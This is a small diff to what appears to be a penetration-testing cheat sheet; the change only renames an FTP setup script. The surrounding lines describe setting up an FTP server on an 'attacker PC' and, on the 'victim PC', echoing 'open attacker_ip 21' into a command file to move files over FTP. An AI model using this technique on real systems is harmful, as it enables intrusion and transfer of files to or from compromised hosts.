@@ -40,8 +40,8 @@ In Attacker PC, create "setup-ftp"
 * /etc/init.d/pure-ftpd restart
 
 In attacker PC, run "setup-ftp"
-* chmod 755 setup-ftp
-* /setup-ftp
+* chmod 755 setupftp.sh
+* /setupftp.sh
 
 In victim PC, use "echo" to create a file with FTP commands
 * echo open attacker_ip 21> ftp.txt
